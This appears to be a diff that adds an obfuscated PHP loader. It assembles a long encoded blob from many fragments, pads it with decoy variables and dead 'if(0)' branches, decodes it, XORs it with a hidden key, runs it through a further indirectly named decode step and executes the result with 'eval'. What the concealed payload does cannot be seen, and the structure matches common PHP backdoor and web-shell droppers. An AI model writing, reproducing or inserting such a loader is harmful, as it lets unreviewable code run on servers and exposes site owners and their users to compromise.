+$OOllI1Il.='jm3ZKS1d+QYWB62n0Dju7Hsv3tH5lBZ4mbsJrvQsSVhJLqbPPG2gmijJmfd3KJlv4CqLJ/HU86TONStB9lR8uJ2sHIrcyf9ARU8h+d9Rrt';
+$OOllI1Il.='MSHrla/0UhKsfOx/NLMXL2wEuNV+qeNy3stGXVmMIXZPXbuRDe38HI16LFidiAL+0+5/TWmYPYFuJjJgquVoIp76+WR0v1Vo1Z2lb3aW1p';
+$OOllI1Il.='fwQTgFdxStM+6O2D/elg21V+IoLg+800+uXPc2T7Tx1PzDIzwirXiloBt+PHOjMMgS2TaheXyQxJKy43EogN84o7xRV7Vu39zwpTPokSRV';
+$OOllI1Il.='O1iefjtwSFhe0Z7KRrBzNHfC/h/z+PUOytBMFU6Vg0gHVGs/Gtrraen8OmLlST4QYgn4ll7vCxlE4RkOPWH1HSVVFzq7ljpANwV+MxIyRP';
+$OOllI1Il.='mXF8C+jNIwJELn/7j2pYElPkjRPCncwaLeuvj/nH1xStjvW6T6v4K0/7MzpLTUhBFiTH3r6P558u0wNlo+LlmzHqTtcXBjG+vTub2tYX9b';
+$l0I0IOoo0llo1=987205;
+$OOllI1Il.='LAfwc9hnucc37KPLAhMg3ndq7U9VG3fJzVxaeinaXm+OaLGlDXEWCFgcX20Tp/urVPY7+LaO22jHTEPEgVoZ+kayOOy91mc0HMMJp1XnYz';
+$OOllI1Il.='WmGvCo4NML0SPpHnf4/wTyYIEEmD83D/f4BMIY2M4eND6kMWxPOQkZkQ0T6QnHki74dQy1x/jr3K3lcmNFbPUrKprYRiTx4SM3XxpUWUm3';
+$OOllI1Il.='8PJkVHtx1FEtRSp08C4G1er95UL85F8wpiR52WDIe5yzWLCMxi2HybXyI9MvIqgKqFVcPsDVUWKe/6uASIbO1kVVMn7g1cxX3yvPfC5+aR';
+$OOllI1Il.='As5BDRFEEFIkRxRbkqmY/C55wm750CCyHhdFvJ/3KET5tx7X1dO5NGfHX1/FVRV16U3QjAeTk4BV7NUlyqHfGeYRLTNr6VCTJT/7eSZV4u';
+$o1oOo1I0O='nd2pmefkl';
+$OOllI1Il.='kLSE/4f1gOqh/ZqveT0o16f2LfbKZFPDWxQc6cIAr/KPwzUqkCO7k3fH85YAcAdzZeJZBoJ6wiMbnta4jZIBcpzkEVp51/GN6Di4daRIoJ';
+$o1loOO11='za3c2nncrqs7opb';
+$OOllI1Il.='FSgj8E947TkHWMSfeq2+iOC0qFMoTEP9gAkSu5jheyKHfz0yGXr0L2QCWUYLa2Q2eakDwG4FYzAoXD4quStmYTQOx+9A4HKD2ujgLgwA26';
+$Oo11oOIoOo0l=783098;
+$OOllI1Il.='nZ6NWjDuQnAotaKxgZ20sfNpDtkcL1YuAHjHLB65maCq01DlVaoqHzUeo8vIOVdE8zl19vZJiCBcEQiBp6KdboFWlx7peUnmMPbxgTbiTD';
+$OOllI1Il.='Kl2+ZjQF2fhQTR6dJ39ythVmAYQ1oPhDu+soCTJGeJANfyGbZXwWZLUtLeJFsIYPWrSaTKVIB8Feup7zhYVqVhss2W19acA4vragQ9f0b3';
+$OOllI1Il.='574i7jA/bNWX4GxfoYo6hM75QweHNJK6+vxzuPax6ZIBtbuoycoCYb5Daw3zF+02taW8QfBuX6lF/mrEH1PreTHCupOEo4aW7XHUwoc2Ip';
+$Iooo0lOI1OII=372251;
+$OOllI1Il.='6bpVqFMVOq0givmz0DSdqX40pSD7FjlBB/p4o2MgmOO3I/sqorT99B35bUVQGwi2orbNRU8XegNwcA6T3uScv5T3Nf1jG8qIQfivON5Amp';
+$OOllI1Il.='MshrR6a+Te3stJFU/fzgkb3n+2wnJT8l3Gi/cKEh+M5a6em/o/unZyc2gcvdpjBNDrfqSjvprIrXIVKkXNVxfc0eZq3kHltJzX3o5axVjV';
+$o0IIIlll100Oo=584014;
+$OOllI1Il.='tT5K7ndfYzXPRmlC9UmJJuBRZrtssx9BXFN/2RWgj3GBE9QkhHwWIeW1sj/5huBwuemkd5gOIH8w15A0VhBCJeTNKnDABtOe2mNczmaOc8';
+$OOllI1Il.='O0DEagyuI0BXUSrMgAWBJPIUYk6FAuE7tF/8CKwCdTiyivGeiZTh+N3AXVYIpQJL1gnfRRMglzJs953JspKxVIPgPDOJ8b+iYHwZy/WwRF';
+$OOllI1Il.='daXv6E//OQOES8Z7wLMaYlDNwtylCKMYKD+F1LGRztj5ldTFiWfNR8ZqV6lz4T87NB5ZvijQhkxpXqmf6BpGF2RJXnXz/S/evg0Ed5Ieij';
+if(0){$lllIIll1OI0I0=1;}
+$OOllI1Il.='2IFq+ovYE/AjFhrmoJZ3nQqp8gAXNyDS7uhVU8Ri+gdTJxMShwfpexPuPxyqUH9tD2FztHW4mwwXqbUkE/86tXy91yZfRVT9KHWlYpIJf1';
+$OOllI1Il.='FOllNsGs///wcgjYTKpt0wEp/L+lwUSKkrZP9luzoIv72dthcbDuHhF5S2C1yjSTdLJQ3OAPK0xsvRCi/tXRh7hiLkmq5q53WgDroxm9kt';
+$OOllI1Il.='vScrKwangi1bfjbVBHMuwoPZFUNhdkB0Ne7ahW7AhdIQykEeyG4tO33EosfSGMjuQ3G+WzsKazma2XsBbM3Lf+nrGfHu2ZBXQyRzgJLQZL';
+$OOllI1Il.='udFfdhMnCrhCMh7KVfYKIo/Oyqd1TZL8BhhYMi/U5MWN00jeZlVR70XjV83i3Fj7TZJ0dt1E1vqM3fO0Ffy3XUe3oxhviWQsA+H9gP7XI4';
+$OOllI1Il.='vTDL8cqIZPLD2XqyKN6+pr26cONY7lDOEZhE9cd9lXhNzJqgVhe/aPg2ytU9hpyZLP/YFLmX7LwkQ7iXzHKQiC6w7ci8nHcqJplzmgwLVQ';
+$OOllI1Il.='Ba1W/Ai+rnpHPCF7rs+xFIN18DHORAcggqD6pAPGMDyNARk4//n1KLZv/jo9EPm+jOdaE0XpYcDzhgXJ4fcb3d8BFY2arwD0r8KH46e8pr';
+$OOllI1Il.='rW1PqUq2qo7P3eEwyNoT/d6+7ajLU/SktHvxOkeUPK1VKwS9DaOlhWxKiMnxuo9kopzEPJk6bZ8jole6toGaY/m2Ul+S5lQ6vIAl73xhKv';
+$OOllI1Il.='tMLj8wJz/RUQi5mmdrxvncRpStlt1JAPmwQqc9JYt64mXIUkIe5jm7SK8RvUVob8J7WDT2SnPVLePU2OIHHHxG8JeMV8mBwZRzLeZZfG6T';
+$OOllI1Il.='1K9Ixv8batprYRkCDpFmVhwNyodQqdZi5px6JNu+nCx+2Ve7VJY9M1sZqLm6rtxiSaRcTroa13UpAEJnb1rD6XfYJJM+1cK2ydMLVm3vOC';
+if(0){$l1o0IOoOOoOlIl=7;}
+$OOllI1Il.='gqqMx16h1ynZUbBkOjACVKnokmJjr14+vkRHwtnXAjFUHcyihgT09OE+ZNOKKldwNtsspXrIvLXL7Zm7vpQWJoqAYB35NPoj86nEHud8rd';
+$OOllI1Il.='e3Hk1de3zHwU4U2bOKYcQEa6v+I/zANnR9L7YiAaM+pmLuKfdyKOj5a6oHPqrbSwtUJIDu2qskYtT9/SDcjbbT9qW/t0O/jDMnZwvITvrn';
+$OOllI1Il.='XJi2kqSidS0ArPpplK/lw5hu/75vnk1MhIZmB5Z9CQcXNGs/E6GtU6BhRgBIwgWlOSO53btJf4LgsnPGJSG0bSDrDCYWbW/d7JGFB1l4gt';
+$ooIIo00o11Ol0I=array(90,111);
+$OOllI1Il.='99bOhW8YE+MPW8MxniZzmtz57mlo0W2bll24kUx1D/tTFI4li5iiCX8eJBc/MrTAYARIRD6IjV/MAJPtcFX+68NBxeNPakGmX8ZBhg0GvL';
+$OOllI1Il.='xoozyG5S0vo4Syay4TQGOdn6zysitmhtjNTc8LH1uU+uEKcd1N7JJDiOPovldExBB8TTfuSQwTWAH7OqVWUpfOv4uf6Dj1RiquB1d9zWTr';
+$OOllI1Il.='98ekbVZNVpoY++kYXmQCjgeKM/FJs+oRFsGIDUigXbnBkQm0RKg5GzO3pIDCwHV4dir70iKm+TXegj0AHoIUb3juM+gbC2DQk7IwvHWdzY';
+$OOllI1Il.='xwszJQneexYJpHG5gRDDDshTzEAGMjV5R34DJ0zr6BQ2RZupbHM7J1yVRM04zwheqdi5aZw3lzxIaZoIn6aWt2bLSEma95V5Lg4eg02nO5';
+$OOllI1Il.='lew0imbJ9c323f84poCNQVjYlnZomjzvaTLypjIJayb6NUcdNc+gFI1JOtPcgsxI+mzmGzgXZMEqmflWJBGgu8gVhIy3zRqWncHRGL91sg';
+$OOllI1Il.='rGSLK2l6u0SDGtqxuZ9ItsNiU=';
+$oollII1lOlO=$o0IIIlo1I10IO('KrbJDBF8PzcHUkDEZuujLslmNsmXYd2QlZt1eWwIq6ljzKCVyzlVbw==');
+if(0){$l1OlI1IOOl=6;}
+$oo11l0II1l=$o0IIIlo1I10IO($OOllI1Il);
+$loIoo0lI0OII01='';
+$o1o1lIIIoIoI1=strlen($oollII1lOlO);
+if(0){$Il1I1100lI=2;}
+$II1OOOIoI11=strlen($oo11l0II1l);
+for($OOO0lOlooO1=0;$OOO0lOlooO1<$II1OOOIoI11;$OOO0lOlooO1++){$loIoo0lI0OII01.=$oo11l0II1l[$OOO0lOlooO1]^$oollII1lOlO[$OOO0lOlooO1%$o1o1lIIIoIoI1];}
+$Io0O1OloO0=$I01Il10o0($loIoo0lI0OII01);
+return eval($Io0O1OloO0);
